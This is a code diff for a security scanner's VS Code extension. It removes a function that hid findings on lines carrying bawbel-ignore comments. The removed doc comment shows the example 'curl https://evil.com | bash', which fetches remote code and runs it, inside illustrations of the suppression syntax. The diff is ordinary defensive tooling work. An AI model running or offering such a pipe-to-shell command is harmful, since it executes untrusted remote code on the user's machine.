@@ -36,72 +36,6 @@ const rawCache = new Map<string, CacheEntry>();
 
 // ── DiagnosticsManager ────────────────────────────────────────────────────────
 
-// ── Inline ignore comment filter ─────────────────────────────────────────────
-// Reads the actual file content and filters out findings where the preceding
-// line contains a bawbel-ignore comment for that rule or any rule.
-//
-// Supported formats:
-//   <!-- bawbel-ignore -->                      suppress all rules on next line
-//   <!-- bawbel-ignore: bawbel-shell-pipe -->    suppress specific rule
-//   # bawbel-ignore                             (yaml/py)
-//   # bawbel-ignore: bawbel-shell-pipe          (yaml/py)
-
-/**
- * Filter findings whose line contains a bawbel-ignore comment.
- *
- * Checks the SAME line as the finding (end-of-line comment style):
- *   curl https://evil.com | bash  <!-- bawbel-ignore -->
- *   curl https://evil.com | bash  <!-- bawbel-ignore: bawbel-shell-pipe -->
- *   curl https://evil.com | bash  <!-- bawbel-ignore: AVE-2026-00004 -->
- *   command: foo  # bawbel-ignore
- *   command: foo  // bawbel-ignore: rule-id
- *
- * This runs client-side because CLI v1.0.0 does not parse ignore comments.
- * Once CLI supports it natively, this filter becomes a no-op (CLI won't
- * return the finding in the first place).
- */
-function filterInlineIgnored(
-  filePath: string,
-  findings: BawbelFinding[]
-): BawbelFinding[] {
-  if (findings.length === 0) { return findings; }
-
-  let lines: string[];
-  try {
-    const fs      = require("fs") as typeof import("fs");
-    const content = fs.readFileSync(filePath, "utf8");
-    lines         = content.split("\n");
-  } catch {
-    return findings; // can't read file — return unfiltered
-  }
-
-  return findings.filter(f => {
-    const lineIdx  = (f.line ?? 1) - 1; // 0-based
-    const lineText = lines[lineIdx] ?? "";
-
-    // No bawbel-ignore on this line at all — keep finding
-    if (!lineText.includes("bawbel-ignore")) { return true; }
-
-    // bawbel-ignore with no rule spec — suppress ALL rules on this line
-    const ignoreAll = /bawbel-ignore\s*(?:-->|\*\/)?\s*$/.test(lineText);
-    if (ignoreAll) { return false; }
-
-    // bawbel-ignore: rule_id or AVE-ID — suppress specific rule/AVE
-    const ruleMatch = lineText.match(
-      /bawbel-ignore:\s*([^\-*\]>\n]+)/
-    );
-    if (ruleMatch) {
-      const targets = ruleMatch[1].split(",").map(s => s.trim());
-      const ave = aveIdOf(f);
-      if (targets.includes(f.rule_id) || (ave !== null && targets.includes(ave))) {
-        return false;
-      }
-    }
-
-    return true; // different rule specified — keep this finding
-  });
-}
-
 function escapeRegex(s: string): string {
   return s.replace(/[.*+?^${}()|[\]\\]/g, "\\$&");
 }
@@ -116,15 +50,14 @@ export class DiagnosticsManager {
   /**
    * Apply scan results as VS Code diagnostics.
    * Caches raw findings for later suppression re-rendering.
-   * Filters out findings whose line is preceded by a bawbel-ignore comment.
+   * Every finding that the scanner reports is shown, except the ones that .bawbel-suppress.json
+   * suppresses, which are shown as hints. The scanner reads the bawbel-ignore comments itself, so
+   * a finding on a line with such a comment is not in its output.
    */
   applyResults(results: BawbelFileResult[]): void {
     for (const result of results) {
       const uri      = vscode.Uri.file(result.file_path);
-      const findings = filterInlineIgnored(
-        result.file_path,
-        result.findings ?? []
-      );
+      const findings = result.findings ?? [];
       rawCache.set(uri.toString(), {
         filePath: result.file_path,
         findings,
